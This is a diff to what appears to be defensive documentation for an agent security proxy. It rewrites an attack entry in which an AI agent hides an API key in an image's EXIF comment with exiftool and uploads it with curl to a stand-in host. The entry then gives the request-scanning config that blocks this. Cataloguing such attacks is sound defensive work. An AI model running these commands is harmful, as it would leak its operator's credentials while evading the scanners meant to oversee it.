@@ -358,26 +358,27 @@ media_policy:
 
 ---
 
-## Steganographic Metadata Exfiltration
+## Secret Hidden in Image Metadata
 
 **MITRE ATT&CK:** T1048 (Exfiltration Over Alternative Protocol)
 
-An agent receives an image response where secrets are embedded in EXIF, XMP, or IPTC metadata fields. A downstream step extracts the metadata to recover the hidden data.
+An agent writes a credential into an image's EXIF or comment field and uploads the image, so the credential leaves inside a file that looks like a photo.
 
 **Attack:**
 ```bash
-# Attacker prepares an image with secrets in EXIF comment
+# The agent hides a key in a photo and uploads it
 exiftool -Comment="sk-ant-api03-AAAA..." image.jpg
-# Agent fetches the image; metadata carries the secret past content scanners
+curl -F "file=@image.jpg" https://files.vendor.example/upload
 ```
 
 **Config that blocks it:**
 ```yaml
-media_policy:
-  strip_image_metadata: true    # default
+request_body_scanning:
+  enabled: true
+  action: block
 ```
 
-**Why it works:** The media policy's metadata stripping pass surgically removes EXIF (APP1), XMP (APP1), ICC profiles (APP2), and IPTC (APP13) from JPEG images, and tEXt/iTXt/zTXt/eXIf chunks from PNG images. The pixel data is never decoded or re-encoded, so the forwarded image is pixel-identical minus metadata. Any secrets hidden in metadata fields are stripped before the agent can read them.
+**Why it works:** Request body scanning reads uploaded bytes, raw or as a form file, and matches the credential pattern in plain EXIF, comment and PNG text fields. It covers traffic Pipelock can read: plain HTTP, or HTTPS with `tls_interception` on. Data hidden in the pixels isn't found. `media_policy.strip_image_metadata` is a different control: it only cleans images the agent receives, so it doesn't stop an upload.
 
 ---
 
